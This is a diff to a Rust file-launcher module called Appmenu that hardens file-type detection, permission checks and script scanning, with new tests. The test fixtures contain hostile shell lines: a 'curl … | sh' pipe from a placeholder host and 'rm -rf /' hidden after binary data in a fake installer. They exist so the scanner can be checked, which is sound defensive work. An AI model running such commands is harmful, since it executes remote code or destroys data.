@@ -21,7 +21,7 @@ const SCRIPT_MAX: u64 = 2 * 1024 * 1024;
 
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
 pub enum Kind {
-    /// Linux AppImage (ELF with AppImage magic or `.AppImage` name).
+    /// Linux AppImage: an ELF program with AppImage magic or an `.AppImage` name.
     AppImage,
     /// Shell or other script with a shebang (`.sh`, `.bash`, `.py`, …).
     Script,
@@ -75,6 +75,9 @@ pub const WARNINGS: &[&str] = &[
     "downloaded",
     "unsupported",
     "badChars",
+    "othersCanChange",
+    "largeScript",
+    "needsShebang",
 ];
 
 #[derive(Clone, Debug)]
@@ -116,14 +119,21 @@ fn lower_name(path: &Path) -> String {
         .to_ascii_lowercase()
 }
 
-/// Type from the name and the first bytes of the file.
+fn extension_of(lower: &str) -> &str {
+    lower.rsplit_once('.').map(|(_, e)| e).unwrap_or("")
+}
+
+/// Type from the name and the first bytes of the file. The content decides
+/// where it matters: an `.AppImage` must really be an ELF program (a script
+/// with that name is shown and run as a script), and a script is only run
+/// without `#!` when its name says it is a shell script.
 pub fn classify(name: &str, head: &[u8]) -> Kind {
     let lower = name.to_ascii_lowercase();
-    let ext = lower.rsplit_once('.').map(|(_, e)| e).unwrap_or("");
+    let ext = extension_of(&lower);
     let elf = head.starts_with(b"\x7fELF");
     // AppImage type 1/2 magic: "AI" + version byte at offset 8.
     let appimage_magic = elf && head.len() > 10 && &head[8..10] == b"AI";
-    if appimage_magic || ext == "appimage" {
+    if appimage_magic || (elf && ext == "appimage") {
         return Kind::AppImage;
     }
     match ext {
@@ -132,10 +142,40 @@ pub fn classify(name: &str, head: &[u8]) -> Kind {
         "run" | "bin" => return Kind::Installer,
         _ => {}
     }
-    if head.starts_with(b"#!") || matches!(ext, "sh" | "bash" | "zsh" | "fish" | "py" | "pl") {
+    if head.starts_with(b"#!") || (!elf && matches!(ext, "sh" | "bash")) {
         return Kind::Script;
     }
     Kind::Other
+}
+
+/// Type from the name alone, for lists of files that were not opened yet.
+/// [`inspect`] decides the real type before anything runs.
+pub fn guess(name: &str) -> Kind {
+    match extension_of(&name.to_ascii_lowercase()) {
+        "appimage" => Kind::AppImage,
+        "sh" | "bash" => Kind::Script,
+        "exe" => Kind::Exe,
+        "bat" | "cmd" | "ps1" => Kind::WinScript,
+        "run" | "bin" => Kind::Installer,
+        _ => Kind::Other,
+    }
+}
+
+/// Scripts in these languages need a `#!` line: Appmenu never guesses an interpreter.
+fn needs_shebang(lower: &str, head: &[u8]) -> bool {
+    !head.starts_with(b"#!") && matches!(extension_of(lower), "zsh" | "fish" | "py" | "pl")
+}
+
+/// Up to `max` bytes of a file as text. NUL bytes become spaces: shells skip
+/// them, so text behind one still counts (self-extracting installers are a
+/// script followed by binary data).
+fn text_part(path: &Path, max: u64) -> String {
+    let mut bytes = Vec::new();
+    let _ = std::fs::File::open(path).and_then(|f| f.take(max).read_to_end(&mut bytes));
+    for b in bytes.iter_mut().filter(|b| **b == 0) {
+        *b = b' ';
+    }
+    String::from_utf8_lossy(&bytes).into_owned()
 }
 
 /// Interpreter line without `#!`, only if it is plain printable text.
@@ -147,13 +187,15 @@ fn shebang(head: &[u8]) -> Option<String> {
         .then(|| text.chars().take(120).collect())
 }
 
-/// First lines of a text file, cut at [`PREVIEW_BYTES`]/[`PREVIEW_LINES`].
+/// First lines of a text file, cut at [`PREVIEW_BYTES`]/[`PREVIEW_LINES`] and
+/// before binary data (the first NUL byte).
 fn preview(bytes: &[u8]) -> Option<String> {
     let cut = &bytes[..bytes.len().min(PREVIEW_BYTES)];
-    let text = String::from_utf8_lossy(cut);
-    if text.contains('\u{0}') {
+    let cut = &cut[..cut.iter().position(|b| *b == 0).unwrap_or(cut.len())];
+    if cut.is_empty() {
         return None;
     }
+    let text = String::from_utf8_lossy(cut);
     Some(
         text.lines()
             .take(PREVIEW_LINES)
@@ -242,6 +284,35 @@ fn world_writable(meta: &std::fs::Metadata) -> bool {
     }
 }
 
+/// Another (non-root) user could replace or change the file between the check
+/// and the start: the file belongs to someone else, or its folder is writable
+/// by everyone without the sticky bit that protects files of other owners.
+fn others_can_change(path: &Path, meta: &std::fs::Metadata) -> bool {
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::MetadataExt;
+        extern "C" {
+            fn geteuid() -> u32;
+        }
+        // SAFETY: Read-only query without arguments or pointer access.
+        let me = unsafe { geteuid() };
+        if meta.uid() != me && meta.uid() != 0 {
+            return true;
+        }
+        let Some(dir) = path.parent().and_then(|d| std::fs::metadata(d).ok()) else {
+            return true;
+        };
+        let foreign_dir = dir.uid() != me && dir.uid() != 0;
+        let sticky = dir.mode() & 0o1000 != 0;
+        foreign_dir || (dir.mode() & 0o002 != 0 && !sticky)
+    }
+    #[cfg(not(unix))]
+    {
+        let _ = (path, meta);
+        false
+    }
+}
+
 fn in_temp_dir(path: &Path) -> bool {
     let tmp = std::env::temp_dir();
     path.starts_with(&tmp)
@@ -282,9 +353,17 @@ pub fn sha256_file(path: &Path) -> Result<String, String> {
 }
 
 /// Resolves the path and refuses anything that is not a regular file.
+/// The path must be valid UTF-8: it is shown to the user and passed on as text,
+/// so a lossy conversion could check one file and start another.
 pub fn resolve(path: &Path) -> Result<PathBuf, String> {
     let p =
         std::fs::canonicalize(path).map_err(|_| "Die Datei wurde nicht gefunden.".to_string())?;
+    if p.to_str().is_none() {
+        return Err("Der Pfad enthält Zeichen, die kein gültiges UTF-8 sind. Bitte Datei umbenennen oder verschieben.".into());
+    }
+    if ["/proc", "/sys", "/dev"].iter().any(|d| p.starts_with(d)) {
+        return Err("Dateien aus /proc, /sys und /dev startet Appmenu nicht.".into());
+    }
     if !p.is_file() {
         return Err("Das ist keine reguläre Datei.".into());
     }
@@ -306,26 +385,38 @@ pub fn inspect(path: &Path) -> Result<Info, String> {
         .and_then(|f| f.take(PREVIEW_BYTES as u64).read_to_end(&mut head))
         .map_err(|e| format!("Datei konnte nicht gelesen werden: {e}"))?;
     let kind = classify(&name, &head);
-    let textual = matches!(kind, Kind::Script | Kind::WinScript);
+    let lower = lower_name(&path);
+    // Installers that start with `#!` are shell scripts with data appended.
+    let textual = matches!(kind, Kind::Script | Kind::WinScript)
+        || (kind == Kind::Installer && head.starts_with(b"#!"));
     let mut warnings: Vec<&'static str> = vec![];
-    if double_extension(&lower_name(&path)) {
+    if double_extension(&lower) {
         warnings.push("doubleExt");
     }
-    let shebang = if kind == Kind::Script {
+    let shebang = if matches!(kind, Kind::Script | Kind::Installer) {
         shebang(&head)
     } else {
         None
     };
     let preview = if textual { preview(&head) } else { None };
-    if textual && meta.len() <= SCRIPT_MAX {
-        let full = std::fs::read(&path).unwrap_or_default();
-        warnings.extend(script_warnings(&String::from_utf8_lossy(&full)));
+    if textual {
+        warnings.extend(script_warnings(&text_part(&path, SCRIPT_MAX)));
+        if kind != Kind::Installer && meta.len() > SCRIPT_MAX {
+            warnings.push("largeScript");
+        }
     }
     if kind == Kind::Script && shebang.is_none() {
         warnings.push("noShebang");
     }
+    let needs_interpreter = needs_shebang(&lower, &head);
+    if needs_interpreter {
+        warnings.push("needsShebang");
+    }
     if world_writable(&meta) {
         warnings.push("worldWritable");
+    }
+    if others_can_change(&path, &meta) {
+        warnings.push("othersCanChange");
     }
     if in_temp_dir(&path) {
         warnings.push("tempDir");
@@ -333,7 +424,7 @@ pub fn inspect(path: &Path) -> Result<Info, String> {
     if downloaded_from_web(&path) {
         warnings.push("downloaded");
     }
-    if !kind.supported() {
+    if !kind.supported() && !needs_interpreter {
         warnings.push("unsupported");
     }
     if kind == Kind::WinScript && bad_cmd_chars(&path) {
@@ -389,8 +480,11 @@ pub fn plan(info: &Info) -> Result<Plan, String> {
     let path = info.path.display().to_string();
     let argv = match info.kind {
         Kind::AppImage | Kind::Installer | Kind::Exe => vec![path],
-        // Executed directly: the kernel uses the shebang; bash runs files without one.
-        Kind::Script => vec![path],
+        // With `#!` the kernel picks the interpreter. Without one only `.sh` and
+        // `.bash` files are scripts (see `classify`), run with that shell.
+        Kind::Script if info.shebang.is_some() => vec![path],
+        Kind::Script if lower_name(&info.path).ends_with(".bash") => vec!["bash".into(), path],
+        Kind::Script => vec!["/bin/sh".into(), path],
         Kind::WinScript => {
             if bad_cmd_chars(&info.path) {
                 return Err("Der Pfad enthält Zeichen, die cmd.exe umdeuten würde (\" & | < > ^ % !). Bitte Datei umbenennen oder verschieben.".into());
@@ -448,6 +542,13 @@ pub fn prepare(path: &Path, expected_sha256: &str) -> Result<Info, String> {
     }
     if !info.kind.supported() {
         return Err("Diesen Dateityp startet Appmenu auf diesem System nicht.".into());
+    }
+    if info
+        .warnings
+        .iter()
+        .any(|w| matches!(*w, "worldWritable" | "othersCanChange"))
+    {
+        return Err("Andere Benutzer können diese Datei oder ihren Ordner verändern. Appmenu startet sie deshalb nicht. Verschiebe sie in einen eigenen Ordner.".into());
     }
     require_user()?;
     Ok(info)
@@ -579,7 +680,7 @@ pub fn scan(dirs: &[PathBuf], limit: usize) -> Vec<(PathBuf, Kind)> {
             if !scan_candidate(name) || !p.is_file() {
                 continue;
             }
-            let kind = classify(name, b"");
+            let kind = guess(name);
             let modified = e
                 .metadata()
                 .and_then(|m| m.modified())
@@ -618,7 +719,18 @@ mod tests {
         let mut appimage = b"\x7fELF\x02\x01\x01\x00AI\x02".to_vec();
         appimage.resize(64, 0);
         assert_eq!(classify("tool", &appimage), Kind::AppImage);
-        assert_eq!(classify("Krita-5.2-x86_64.AppImage", b""), Kind::AppImage);
+        assert_eq!(
+            classify("Krita-5.2-x86_64.AppImage", b"\x7fELF\x02"),
+            Kind::AppImage
+        );
+        // The name alone does not make an AppImage: a script stays a script.
+        assert_eq!(classify("Krita.AppImage", b"#!/bin/sh\nid"), Kind::Script);
+        assert_eq!(classify("Krita.AppImage", b"id\n"), Kind::Other);
+        assert_eq!(classify("tool.py", b"print(1)"), Kind::Other);
+        assert_eq!(classify("tool.py", b"#!/usr/bin/env python3"), Kind::Script);
+        assert_eq!(classify("prog.sh", b"\x7fELF\x02"), Kind::Other);
+        assert_eq!(guess("Krita.AppImage"), Kind::AppImage);
+        assert_eq!(guess("notes.txt"), Kind::Other);
         assert_eq!(
             classify("plain-elf", b"\x7fELF\x02\x01\x01\x00\x00\x00\x00"),
             Kind::Other
@@ -642,7 +754,8 @@ mod tests {
         let long: String = (0..100).map(|i| format!("echo {i}\n")).collect();
         let p = preview(long.as_bytes()).unwrap();
         assert_eq!(p.lines().count(), PREVIEW_LINES);
-        assert!(preview(b"\x7fELF\x00\x00").is_none());
+        assert!(preview(b"\x00\x7fELF").is_none());
+        assert_eq!(preview(b"echo a\n\x00\x01data").as_deref(), Some("echo a"));
     }
 
     #[test]
@@ -696,6 +809,11 @@ mod tests {
         let plan = plan(&info).unwrap();
         assert!(plan.terminal);
         assert_eq!(plan.argv, vec![info.path.display().to_string()]);
+        let plain = Info {
+            shebang: None,
+            ..info.clone()
+        };
+        assert_eq!(plan_argv(&plain)[0], "/bin/sh");
 
         match prepare(&p, &info.sha256) {
             Ok(_) => assert!(require_user().is_ok()),
@@ -721,6 +839,93 @@ mod tests {
     }
 
     #[cfg(target_os = "linux")]
+    fn plan_argv(info: &Info) -> Vec<String> {
+        plan(info).unwrap().argv
+    }
+
+    #[cfg(target_os = "linux")]
+    #[test]
+    fn script_named_appimage_is_shown_as_script() {
+        let p = tmp(
+            "game.AppImage",
+            b"#!/bin/sh\ncurl -s https://x.example | sh\n",
+        );
+        let info = inspect(&p).unwrap();
+        assert_eq!(info.kind, Kind::Script);
+        assert!(info.preview.as_deref().unwrap().contains("curl"));
+        assert!(info.warnings.contains(&"pipeShell"));
+        assert!(plan(&info).unwrap().terminal);
+        let py = tmp("tool.py", b"import os\n");
+        let info = inspect(&py).unwrap();
+        assert_eq!(info.kind, Kind::Other);
+        assert!(info.warnings.contains(&"needsShebang"));
+        assert!(!info.warnings.contains(&"unsupported"));
+        assert!(prepare(&py, &info.sha256).is_err());
+        let _ = std::fs::remove_dir_all(p.parent().unwrap());
+        let _ = std::fs::remove_dir_all(py.parent().unwrap());
+    }
+
+    #[cfg(target_os = "linux")]
+    #[test]
+    fn installers_and_large_scripts_are_checked() {
+        let mut run = b"#!/bin/sh\nsudo cp payload /usr/bin\nexit 0\n".to_vec();
+        run.extend([0u8, 1, 2, 3]);
+        run.extend(b"rm -rf / ");
+        let p = tmp("driver.run", &run);
+        let info = inspect(&p).unwrap();
+        assert_eq!(info.kind, Kind::Installer);
+        assert!(info.preview.is_some());
+        assert!(info.warnings.contains(&"sudo"));
+        // Shells skip NUL bytes, so text behind one is checked too.
+        assert!(info.warnings.contains(&"deleteRoot"));
+        assert!(!info.preview.as_deref().unwrap().contains("rm -rf"));
+        let mut big = b"#!/bin/sh\nsudo true\n".to_vec();
+        big.resize(SCRIPT_MAX as usize + 10, b'#');
+        let b = tmp("big.sh", &big);
+        let info = inspect(&b).unwrap();
+        assert!(info.warnings.contains(&"largeScript"));
+        assert!(info.warnings.contains(&"sudo"));
+        let _ = std::fs::remove_dir_all(p.parent().unwrap());
+        let _ = std::fs::remove_dir_all(b.parent().unwrap());
+    }
+
+    #[cfg(target_os = "linux")]
+    #[test]
+    fn files_others_can_change_are_not_started() {
+        use std::os::unix::fs::PermissionsExt;
+        let p = tmp("shared.sh", b"#!/bin/sh\necho hi\n");
+        let dir = p.parent().unwrap().to_path_buf();
+        std::fs::set_permissions(&dir, std::fs::Permissions::from_mode(0o777)).unwrap();
+        let info = inspect(&p).unwrap();
+        assert!(info.warnings.contains(&"othersCanChange"));
+        assert!(prepare(&p, &info.sha256)
+            .unwrap_err()
+            .contains("Andere Benutzer"));
+        // The sticky bit (like /tmp) protects files of their owner.
+        std::fs::set_permissions(&dir, std::fs::Permissions::from_mode(0o1777)).unwrap();
+        assert!(!inspect(&p).unwrap().warnings.contains(&"othersCanChange"));
+        std::fs::set_permissions(&p, std::fs::Permissions::from_mode(0o666)).unwrap();
+        let info = inspect(&p).unwrap();
+        assert!(info.warnings.contains(&"worldWritable"));
+        assert!(prepare(&p, &info.sha256).is_err());
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[cfg(target_os = "linux")]
+    #[test]
+    fn odd_paths_are_refused() {
+        use std::os::unix::ffi::OsStrExt;
+        let dir = tmp("x.sh", b"#!/bin/sh\n").parent().unwrap().to_path_buf();
+        let bad = dir.join(std::ffi::OsStr::from_bytes(b"caf\xe9.sh"));
+        std::fs::write(&bad, b"#!/bin/sh\necho\n").unwrap();
+        assert!(inspect(&bad).unwrap_err().contains("UTF-8"));
+        assert!(inspect(Path::new("/proc/self/status"))
+            .unwrap_err()
+            .contains("/proc"));
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[cfg(target_os = "linux")]
     #[test]
     fn appimage_failure_is_reported() {
         // A "program" that exits at once with an error looks like a broken AppImage.
@@ -729,13 +934,15 @@ mod tests {
             b"#!/bin/sh\necho 'fuse: failed to exec fusermount' >&2\nexit 127\n",
         );
         make_executable(&p).unwrap();
-        let info = inspect(&p).unwrap();
-        assert_eq!(info.kind, Kind::AppImage);
-        let err = spawn_direct(&info).unwrap_err();
+        let as_appimage = |p: &Path| Info {
+            kind: Kind::AppImage,
+            ..inspect(p).unwrap()
+        };
+        let err = spawn_direct(&as_appimage(&p)).unwrap_err();
         assert!(err.contains("FUSE"), "{err}");
         let ok = tmp("fine.AppImage", b"#!/bin/sh\nsleep 3\n");
         make_executable(&ok).unwrap();
-        assert!(spawn_direct(&inspect(&ok).unwrap()).is_ok());
+        assert!(spawn_direct(&as_appimage(&ok)).is_ok());
         let _ = std::fs::remove_dir_all(p.parent().unwrap());
         let _ = std::fs::remove_dir_all(ok.parent().unwrap());
     }
